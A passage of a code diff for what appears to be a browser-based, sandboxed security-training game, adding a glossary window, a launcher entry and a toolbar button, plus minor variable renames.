+    if (!t2 || (session._counted ??= /* @__PURE__ */ new Set()).has(v)) return;
     session._counted.add(v);
-    progression.flag(t.name);
+    progression.flag(t2.name);
     if (session._counted.size === session.targets.length) progression.sweep();
   }
   function startDaily() {
@@ -10726,6 +11349,14 @@ ${u}
     wm.setTray([h("div", { class: "tray" }, h("b", { style: { color: win ? "var(--green)" : "var(--red)" } }, win ? "\u2713 DEFENDED" : "\u2717 BREACHED"))]);
     wm.toast(`<b>${win ? "You held the line!" : "They got in."}</b> ${reason}`, win ? "good" : "bad");
   }
+  function openGlossary(id) {
+    const ws = wm.wss.findIndex((l) => l.some((x) => x.app.glossary));
+    if (ws < 0) return wm.open(GlossaryApp(id), { tag: "glossary" });
+    const win = wm.wss[ws].find((x) => x.app.glossary);
+    wm.goWs(ws);
+    if (id) win.app.show(id);
+    wm.setFocus(win);
+  }
   function registerLauncher() {
     const L = [
       { name: "Terminal", icon: ICON.term, desc: "Super+Enter", run: () => {
@@ -10744,6 +11375,7 @@ ${u}
       { name: "Flags", icon: ICON.flag, desc: "scoreboard", run: () => session && session.targets.length && wm.open(ScoreApp(session, wm), { tag: "flags" }) },
       { name: "Color theme", icon: ICON.palette, desc: "change the look", run: () => wm.themes.show() },
       { name: "Guided tour", icon: ICON.shield, desc: "with the Arch Knight", run: () => runTour() },
+      { name: "Glossary", icon: ICON.glossary, desc: "F1 \xB7 terms explained", run: () => openGlossary() },
       { name: "Help", icon: ICON.help, desc: "how to use this", run: () => wm.open(HelpApp()) }
     ];
     L.forEach((i) => wm.addLaunch(i));
@@ -10755,7 +11387,7 @@ ${u}
     wm.goWs(0);
   }
   function runTour() {
-    return startTour({ wm, session: () => session, home, lab: startSandbox, missions: openMissions, mission: (id) => startMission(byId(id)) });
+    return startTour({ wm, session: () => session, home, lab: startSandbox, missions: openMissions, mission: (id) => startMission(byId2(id)) });
   }
   var BOOT = ["[ OK ] Reached target TAyriBox base system", "[ OK ] Started simulated network 10.10.10.0/24", "[ OK ] Started lab web + database services", "[ OK ] Loaded detection rules", "[ OK ] Mounted self-contained sandbox (no real network access)", "[ OK ] Started tiling desktop"];
   async function boot() {
@@ -10775,6 +11407,8 @@ ${u}
     wm = new WM(el("#root"));
     campaign = new Campaign({ wm, startMission, clearAll, startSandbox });
     registerLauncher();
+    initGlossary({ open: openGlossary });
+    wm.addBarButton(h("button", { title: "Look up a term or command (F1)", onclick: () => openGlossary() }, h("span", { html: ICON.glossary }), "Glossary"));
     mountProgress(wm, progression, { openProfile, openDaily: startDaily });
     const first = !tourSeen();
     if (first) {
@@ -10793,7 +11427,7 @@ ${u}
   window.addEventListener("DOMContentLoaded", main);
   window.__ch = { startDaily, openProfile, progression, get campaign() {
     return campaign;
-  }, runTour, startMission, startSandbox, startLive, byId, get session() {
+  }, runTour, startMission, startSandbox, startLive, byId: byId2, openGlossary, get session() {
     return session;
   }, get wm() {
     return wm;
